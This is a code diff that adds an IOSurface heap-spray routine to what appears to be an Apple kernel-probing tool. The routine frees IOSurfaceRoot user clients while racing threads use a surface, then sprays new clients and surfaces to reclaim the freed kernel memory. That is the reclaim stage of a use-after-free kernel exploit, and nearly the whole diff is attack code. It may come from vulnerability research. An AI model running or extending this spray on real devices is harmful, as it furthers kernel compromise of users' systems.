@@ -165,3 +165,81 @@ void ProbeIOSurface_UAF(void) {
 
     [[ProbeLog shared] log:@"UAF: finished 200 rounds without panic (may still have hit silently)"];
 }
+
+static io_connect_t OpenSurfaceRoot(void) {
+    io_service_t svc = IOServiceGetMatchingService(kIOMainPortDefault,
+        IOServiceMatching("IOSurfaceRoot"));
+    if (!svc) return 0;
+    io_connect_t conn = 0;
+    IOServiceOpen(svc, mach_task_self(), 0, &conn);
+    IOObjectRelease(svc);
+    return conn;
+}
+
+void ProbeIOSurface_Spray(void) {
+    if (!LoadIOSurface()) return;
+    [[ProbeLog shared] log:@"IOSurface spray: start (multi-client reclaim test)"];
+
+    mach_port_t wp = MACH_PORT_NULL;
+    mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &wp);
+    mach_port_insert_right(mach_task_self(), wp, wp, MACH_MSG_TYPE_MAKE_SEND);
+
+    uint64_t in[3] = { 1, 2, 3 };
+    uint64_t ref = 0x1122334455667788ULL;
+    uint32_t soc = 0;
+
+    for (int round = 0; round < 40; round++) {
+        io_connect_t keep[8] = {0};
+        for (int i = 0; i < 8; i++) {
+            keep[i] = OpenSurfaceRoot();
+            if (keep[i]) {
+                IOConnectCallAsyncMethod(keep[i], 17, wp, &ref, 1,
+                                         NULL, 0, in, sizeof(in), NULL, &soc, NULL, NULL);
+            }
+        }
+
+        IOSurfaceRef surf[4] = {0};
+        for (int i = 0; i < 4; i++) surf[i] = CreateBGRA(64, 4, 64 * 4 * 4);
+
+        UAFThreadCtx ctx = { .surface = surf[0], .stop = 0 };
+        pthread_t th[4];
+        int made = 0;
+        if (surf[0]) {
+            for (int i = 0; i < 4; i++) {
+                if (pthread_create(&th[i], NULL, UAFThread, &ctx) == 0) made++;
+            }
+        }
+
+        usleep(200 + (round % 20) * 50);
+
+        // Free half of the registered clients while lock traffic is running.
+        for (int i = 0; i < 4; i++) {
+            if (keep[i]) { IOServiceClose(keep[i]); keep[i] = 0; }
+        }
+
+        // Spray new clients to reclaim the freed user-client slots.
+        for (int i = 0; i < 32; i++) {
+            io_connect_t c = OpenSurfaceRoot();
+            if (c) IOServiceClose(c);
+        }
+
+        // Spray surfaces to churn the IOSurface zone.
+        for (int i = 0; i < 64; i++) {
+            IOSurfaceRef s = CreateBGRA(64, 4, 64 * 4 * 4);
+            if (s) CFRelease((CFTypeRef)s);
+        }
+
+        ctx.stop = 1;
+        for (int i = 0; i < made; i++) pthread_join(th[i], NULL);
+        for (int i = 0; i < 4; i++) if (surf[i]) CFRelease((CFTypeRef)surf[i]);
+        for (int i = 4; i < 8; i++) if (keep[i]) IOServiceClose(keep[i]);
+
+        if ((round % 5) == 4) {
+            [[ProbeLog shared] log:@"IOSurface spray: completed round %d", round];
+        }
+    }
+
+    mach_port_deallocate(mach_task_self(), wp);
+    mach_port_mod_refs(mach_task_self(), wp, MACH_PORT_RIGHT_RECEIVE, -1);
+    [[ProbeLog shared] log:@"IOSurface spray: finished 40 rounds without panic"];
+}
